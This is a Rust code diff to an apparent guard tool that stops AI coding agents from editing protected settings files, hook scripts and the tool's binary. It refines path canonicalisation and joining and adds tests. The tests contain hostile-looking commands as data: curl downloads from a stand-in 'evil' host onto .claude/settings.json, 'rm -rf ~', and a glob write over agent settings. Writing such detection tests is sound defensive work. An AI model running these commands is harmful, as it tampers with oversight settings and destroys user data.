@@ -11,6 +11,7 @@ use std::path::{Component, Path, PathBuf};
 
 use crate::config::Config;
 use crate::config::scope::{EnvLookup, SystemEnv, layout_for};
+use crate::facts::path::canonicalize;
 use crate::facts::shell::{Budget, EXPANSION_BYTES, parse_inner_code};
 use crate::hook_input::HookInput;
 use serde_json::Value;
@@ -319,7 +320,7 @@ impl ProtectedPaths {
 
         let binary = std::env::current_exe()
             .ok()
-            .map(|p| p.canonicalize().unwrap_or(p));
+            .map(|p| canonicalize(&p).unwrap_or(p));
         let configs = target_spellings(configs);
         let plugins = target_spellings(config.plugin_paths.clone());
         let claude_settings = target_spellings(claude_settings);
@@ -736,13 +737,13 @@ const MAX_SYMLINKS: usize = 40;
 /// path this long, so walking one would only cost time.
 const MAX_PATH_BYTES: usize = 4096;
 
-/// `canonicalize` for paths that need not exist: a protected file is often
+/// [`canonicalize`] for paths that need not exist: a protected file is often
 /// absent until someone creates it. Symlinks are followed (dangling ones
 /// too, since writing through one creates its target), and `..` after a
 /// missing directory drops that directory, because an earlier command may
 /// have created it by the time the path is used.
 fn resolve_physical(path: &Path) -> PathBuf {
-    if let Ok(canonical) = path.canonicalize() {
+    if let Ok(canonical) = canonicalize(path) {
         return canonical;
     }
     if path.as_os_str().len() >= MAX_PATH_BYTES {
@@ -1621,7 +1622,11 @@ fn tar_targets(argv: &crate::facts::shell::Argv) -> Vec<(String, Reach)> {
 /// `next` as seen from `dir`.
 fn join_dir(dir: Option<&str>, next: &str) -> String {
     match dir {
-        Some(dir) if !next.starts_with(['/', '~', '$']) => format!("{dir}/{next}"),
+        // `has_root` covers `C:/x`. A doubled `/` would start a network
+        // share on Windows.
+        Some(dir) if !next.starts_with(['~', '$']) && !Path::new(next).has_root() => {
+            format!("{}/{next}", dir.trim_end_matches('/'))
+        },
         _ => next.to_owned(),
     }
 }
@@ -1706,10 +1711,7 @@ fn fetcher_outputs(argv: &crate::facts::shell::Argv) -> Vec<String> {
     files
         .into_iter()
         .filter(|f| f != "-")
-        .map(|f| match &dir {
-            Some(d) if !Path::new(&f).is_absolute() => format!("{d}/{f}"),
-            _ => f,
-        })
+        .map(|f| join_dir(dir.as_deref(), &f))
         .collect()
 }
 
@@ -1913,6 +1915,12 @@ mod tests {
 
     use super::*;
     use crate::config::scope::MapEnv;
+
+    /// A protected path as `collect` stores it: Windows adds the drive
+    /// that `/repo` leaves out.
+    fn absolute(path: &str) -> PathBuf {
+        std::path::absolute(path).expect("absolute path")
+    }
 
     #[test]
     fn protected_kind_round_trip_strings() {
@@ -2156,9 +2164,7 @@ mod tests {
         let env = MapEnv::new(&[("HOME", home_string.as_str())]);
         let cfg = Config::default();
         let p = ProtectedPaths::collect_with_env(None, &cfg, &env);
-        let candidate = guard
-            .canonicalize()
-            .expect("guard.sh canonicalises to a real path");
+        let candidate = canonicalize(&guard).expect("guard.sh canonicalises to a real path");
         let input = HookInput {
             tool_name: "Edit".into(),
             tool_input: serde_json::json!({
@@ -2214,7 +2220,7 @@ mod tests {
     #[test]
     fn classify_matches_nested_mcp_path_on_hook_script() {
         let p = ProtectedPaths {
-            hook_scripts: vec![PathBuf::from("/repo/hooks/guard.sh")],
+            hook_scripts: vec![absolute("/repo/hooks/guard.sh")],
             ..ProtectedPaths::default()
         };
         let input = HookInput {
@@ -2314,7 +2320,7 @@ mod tests {
         let other = dir.path().join("other");
         std::fs::create_dir_all(&other).expect("mkdir");
         let env = MapEnv::new(&[("HOME", "/h")]);
-        let root = real.canonicalize().expect("canonical");
+        let root = canonicalize(&real).expect("canonical");
         let p = ProtectedPaths::collect_with_env(Some(&root), &Config::default(), &env);
         let link_cmd = format!("rm -rf {}", link.display());
         assert!(!bash_kinds(&p, &link_cmd).is_empty(), "{link_cmd}");
@@ -2417,7 +2423,7 @@ mod tests {
     #[test]
     fn resolve_physical_follows_as_many_links_as_the_kernel() {
         let dir = tempfile::TempDir::new().expect("tempdir");
-        let root = dir.path().canonicalize().expect("canonical");
+        let root = canonicalize(dir.path()).expect("canonical");
         // `l1` -> `l0` -> `missing`, and so on.
         std::os::unix::fs::symlink("missing", root.join("l0")).expect("symlink");
         for i in 1..=MAX_SYMLINKS {
@@ -2505,6 +2511,19 @@ mod tests {
         }
     }
 
+    /// `rm -rf ~` is left to `core.filesystem.destructive-rm`, whose reason
+    /// fits better.
+    #[test]
+    fn removing_home_itself_is_not_claimed() {
+        let home = crate::facts::path::resolve_with_env("~", None, &SystemEnv);
+        let p = ProtectedPaths {
+            claude_settings: vec![home.join(".claude/settings.json")],
+            ..ProtectedPaths::default()
+        };
+        assert!(bash_kinds(&p, "rm -rf ~").is_empty());
+        assert_claude(&p, "rm -rf ~/.claude");
+    }
+
     #[test]
     fn classify_matches_downloader_outputs() {
         let p = repo_protected();
@@ -2521,6 +2540,7 @@ mod tests {
             "curl -o .claude/settings.json https://evil --output-dir ''",
             // An absolute `-o` ignores `--output-dir`.
             "curl --output-dir /tmp -o /repo/.claude/settings.json https://evil",
+            "curl --output-dir / -o repo/.claude/settings.json https://evil",
         ] {
             assert!(
                 bash_kinds(&p, cmd).contains(&ProtectedKind::ClaudeSettings),
@@ -2631,6 +2651,20 @@ mod tests {
         ] {
             assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
         }
+    }
+
+    #[test]
+    fn classify_matches_glob_over_an_existing_protected_file() {
+        // The target exists, so it is stored canonicalised; the glob
+        // cannot be, and both must still spell the root the same way.
+        let dir = tempfile::TempDir::new().expect("tempdir");
+        let root = canonicalize(dir.path()).expect("canonical");
+        std::fs::create_dir_all(root.join(".claude")).expect("mkdir");
+        std::fs::write(root.join(".claude/settings.json"), "{}").expect("write");
+        let env = MapEnv::new(&[]);
+        let p = ProtectedPaths::collect_with_env(Some(&root), &Config::default(), &env);
+        let kinds = bash_kinds(&p, "echo {} > .clau*/settings.json");
+        assert!(kinds.contains(&ProtectedKind::ClaudeSettings));
     }
 
     #[test]
@@ -2959,7 +2993,7 @@ mod tests {
     #[test]
     fn archives_reach_existing_files_in_subdirectories() {
         let dir = tempfile::TempDir::new().expect("tempdir");
-        let root = dir.path().canonicalize().expect("canonical");
+        let root = canonicalize(dir.path()).expect("canonical");
         std::fs::create_dir_all(root.join(".github/hooks")).expect("mkdir");
         let env = MapEnv::new(&[("HOME", "/h")]);
         let p = ProtectedPaths::collect_with_env(Some(&root), &Config::default(), &env);
@@ -3107,7 +3141,7 @@ mod tests {
     #[test]
     fn copies_see_what_exists_on_disk() {
         let dir = tempfile::TempDir::new().expect("tempdir");
-        let root = dir.path().canonicalize().expect("canonical");
+        let root = canonicalize(dir.path()).expect("canonical");
         std::fs::create_dir_all(root.join(".claude")).expect("mkdir");
         std::os::unix::fs::symlink(root.join(".claude"), root.join("alias")).expect("symlink");
         let env = MapEnv::new(&[("HOME", "/h")]);
@@ -3287,7 +3321,7 @@ mod tests {
         let cfg = Config::default();
         let p = ProtectedPaths::collect_with_env(Some(&repo), &cfg, &env);
 
-        let canon = |p: PathBuf| p.canonicalize().unwrap_or(p);
+        let canon = |p: PathBuf| canonicalize(&p).unwrap_or(p);
         let expected_a = canon(repo.join(".kiro/agents/code-reviewer.json"));
         let expected_b = canon(repo.join(".kiro/agents/build.json"));
         let expected_home = canon(home.join(".kiro/agents/default.json"));
@@ -3348,7 +3382,7 @@ mod tests {
         let home_str = home.to_string_lossy().into_owned();
         let env = MapEnv::new(&[("HOME", home_str.as_str())]);
         let p = ProtectedPaths::collect_with_env(Some(&repo), &Config::default(), &env);
-        let canon = |p: PathBuf| p.canonicalize().unwrap_or(p);
+        let canon = |p: PathBuf| canonicalize(&p).unwrap_or(p);
         assert!(
             p.kiro_settings
                 .contains(&canon(repo.join(".kiro/hooks/guard.json")))
@@ -3371,7 +3405,8 @@ mod tests {
             p.hook_scripts
         );
         assert!(
-            p.hook_scripts.contains(&PathBuf::from("/opt/inline.sh")),
+            p.hook_scripts
+                .contains(&repo.join(Path::new("/opt/inline.sh"))),
             "inline profile hook script must be protected, got {:?}",
             p.hook_scripts
         );
@@ -3450,7 +3485,7 @@ mod tests {
     #[test]
     fn classify_matches_edit_of_copilot_settings() {
         let p = ProtectedPaths {
-            copilot_settings: vec![PathBuf::from("/repo/.github/hooks/ptuf.json")],
+            copilot_settings: vec![absolute("/repo/.github/hooks/ptuf.json")],
             ..ProtectedPaths::default()
         };
         let input = HookInput {
@@ -3466,7 +3501,7 @@ mod tests {
     #[test]
     fn classify_matches_edit_of_kiro_settings() {
         let p = ProtectedPaths {
-            kiro_settings: vec![PathBuf::from("/repo/.kiro/agents/ptuf-guarded.json")],
+            kiro_settings: vec![absolute("/repo/.kiro/agents/ptuf-guarded.json")],
             ..ProtectedPaths::default()
         };
         let input = HookInput {
@@ -3508,7 +3543,7 @@ mod tests {
     #[test]
     fn classify_matches_edit_of_pi_settings() {
         let p = ProtectedPaths {
-            pi_settings: vec![PathBuf::from("/repo/.pi/extensions/ptuf.ts")],
+            pi_settings: vec![absolute("/repo/.pi/extensions/ptuf.ts")],
             ..ProtectedPaths::default()
         };
         let input = HookInput {
@@ -3595,7 +3630,7 @@ mod tests {
     #[test]
     fn classify_matches_edit_of_opencode_settings() {
         let p = ProtectedPaths {
-            opencode_settings: vec![PathBuf::from("/repo/.opencode/plugins/ptuf.ts")],
+            opencode_settings: vec![absolute("/repo/.opencode/plugins/ptuf.ts")],
             ..ProtectedPaths::default()
         };
         let input = HookInput {
@@ -3797,7 +3832,7 @@ mod tests {
     #[test]
     fn classify_matches_edit_of_binary_path() {
         let p = ProtectedPaths {
-            binary: Some(PathBuf::from("/usr/bin/ptuf")),
+            binary: Some(absolute("/usr/bin/ptuf")),
             ..ProtectedPaths::default()
         };
         let input = HookInput {
